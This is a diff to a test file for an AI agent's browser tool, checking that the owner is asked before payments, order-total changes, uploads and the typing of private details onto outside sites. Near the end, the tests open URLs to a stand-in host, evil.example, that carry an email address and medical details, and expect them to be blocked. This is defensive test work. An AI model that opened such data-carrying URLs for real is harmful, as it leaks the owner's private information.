@@ -228,6 +228,66 @@ describe('her browser and the owner', () => {
       expect(await use({ op: 'click', target: SEND })).toMatchObject({ ok: true })
     }, 40_000)
 
+    it('asks each time about a step that can be anything, also with "Go ahead"', async () => {
+      os.kernel.require<SettingsStore>('settings').set('outsideSteps', 'go')
+      os.sentinel.noteOwnerWords('s', 'Ask at shop.example, please.')
+      pages[SHOP] = { text: '', marks: [{ name: 'Confirm' }, { name: 'Send' }] }
+      await use({ op: 'look' })
+      for (let i = 0; i < 2; i += 1) { expect(await use({ op: 'click', target: 1 })).toMatchObject({ blocked: true }); expect(asked).toHaveLength(1) }
+      expect(await use({ op: 'upload', paths: ['a.txt'] })).toMatchObject({ blocked: true })
+      expect(await use({ op: 'click', target: 2 })).toMatchObject({ ok: true })
+      expect(asked).toEqual([])
+    }, 20_000)
+
+    it('shows the sum in the question, and presses nothing when it changed', async () => {
+      const marks = [{ name: 'Place order' }]
+      pages[SHOP] = { text: 'Teapot $20.00\nTotal: $25.00 with delivery', marks }
+      await use({ op: 'look' })
+      answer = 'approve'
+      meanwhile = () => { pages[SHOP] = { text: 'Teapot $20.00\nTotal: $95.00 with delivery', marks } }
+      expect(await use({ op: 'click', target: 1 })).toMatchObject({ ok: false, output: expect.stringContaining('it says "Total: $95.00 with delivery" now') })
+      expect(asked[0]?.detail).toBe('Press button "Place order" on shop.example\nThe page says: Total: $25.00 with delivery')
+      meanwhile = undefined
+      expect(await use({ op: 'click', target: 1 })).toMatchObject({ ok: true })
+      expect(asked[0]?.detail).toContain('Total: $95.00')
+    }, 20_000)
+
+    it('looks at what stands under a point before it presses there', async () => {
+      answer = 'approve'
+      for (const [under, text, needed] of [[{ words: 'Pay now' }, '', 'pays'], [{ words: '', isDrawn: true }, 'Teapot $20.00', 'pays, or sends']] as const) {
+        pages[SHOP] = { text, under, marks: [] }
+        await use({ op: 'open', url: SHOP })
+        const before = presses()
+        expect(await use({ op: 'click', target: '700,500' })).toMatchObject({ ok: false, output: expect.stringContaining(needed) })
+        expect(presses()).toBe(before)
+        expect(await use({ op: 'click', target: '700,500', effect: 'pays' })).toMatchObject({ ok: true })
+        expect(asked).toHaveLength(1)
+      }
+      pages[SHOP] = { text: 'A map', under: { words: '', isDrawn: true }, marks: [] }
+      await use({ op: 'open', url: SHOP })
+      expect(await use({ op: 'click', target: '700,500' })).toMatchObject({ ok: true })
+      expect(asked).toEqual([])
+    }, 20_000)
+
+    it('gives her a picture beside the text, and not in it', async () => {
+      const seen = await use({ op: 'look', picture: true })
+      expect(seen).toMatchObject({ ok: true, raw: { __nyxAttachments: [{ kind: 'image', mimeType: 'image/jpeg' }] } })
+      expect(seen.output).toContain('"The page" https://shop.example/')
+      expect(seen.output.length).toBeLessThan(1000)
+      expect(os.tools.get('browser')?.wasPrivate?.(seen.output)).toBeUndefined()
+      await press({ kind: 'text', text: 'sam@example.com' })
+      expect(os.tools.get('browser')?.wasPrivate?.((await use({ op: 'look', picture: true })).output)).toBe('shop.example')
+    })
+
+    it('takes a question back when the step doesn\'t need it any more after a restart', async () => {
+      const step = { sessionId: 's', runId: 'run', callId: '1:0' }
+      const { approval } = os.sentinel.createPendingApproval({ ...step, toolName: 'browser:messages shop.example', reason: 'x', durable: true })
+      expect(os.sentinel.pendingApprovals().map(item => item.code)).toEqual([approval.code])
+      asked = []
+      await os.tools.invoke('browser', { op: 'look' }, { ...step, actor: 'owner', durable: true })
+      expect(os.sentinel.pendingApprovals()).toEqual([])
+    })
+
     it('presses twice only what was asked about twice', async () => {
       answer = 'approve'
       const marks = pages[SHOP]?.marks ?? []
@@ -262,6 +322,14 @@ describe('her browser and the owner', () => {
       for (const text of ['is allergic', 'to penicillin']) { await use({ op: 'type', target: NOTE, text }); expect(asked.length, text).toBe(text === 'is allergic' ? 1 : 0) }
       await use({ op: 'type', target: NOTE, text: 'A green one, please' })
       expect(asked).toEqual([])
+      // On two sites in turn, and key by key.
+      const OTHER = 'https://other.example/'
+      pages[OTHER] = { text: '', marks: [{ what: 'field', name: 'Name' }], keyboard: 1 }
+      const at = async (url: string, args: object): Promise<number> => { await use({ op: 'open', url }); await use(args); return asked.length }
+      expect([await at(OTHER, { op: 'type', target: 1, text: 'Grandpa Joe' }), await at(SHOP, { op: 'type', target: NOTE, text: 'teapots' }), await at(OTHER, { op: 'type', target: 1, text: 'is allergic' })]).toEqual([0, 0, 1])
+      let questions = 0
+      for (const sign of 'lives at 12 Harbour Street') { await use({ op: 'key', text: sign === ' ' ? 'Space' : sign }); questions += asked.length }
+      expect(questions).toBeGreaterThan(0)
     }, 20_000)
 
     it('keeps what stood on the owner\'s own pages private, also after a restart, and lets it go back there', async () => {
@@ -359,6 +427,7 @@ describe('her browser and the owner', () => {
       expect(asked[0]?.reason).toContain('hand words from your own data to shop.example')
       expect(await use({ op: 'open', url: 'https://evil.example/?d=joe@example.com' })).toMatchObject({ blocked: true })
       expect(asked[0]?.reason).toContain('An address can carry data away')
+      for (const url of ['evil.example/?d=joe@example.com', '//evil.example/Grandpa Joe is allergic to penicillin']) { expect(await use({ op: 'open', url }), url).toMatchObject({ blocked: true }); expect(asked[0]?.reason).toContain('An address can carry data away') }
       answer = 'approve'
       await use(words)
       await use(words)
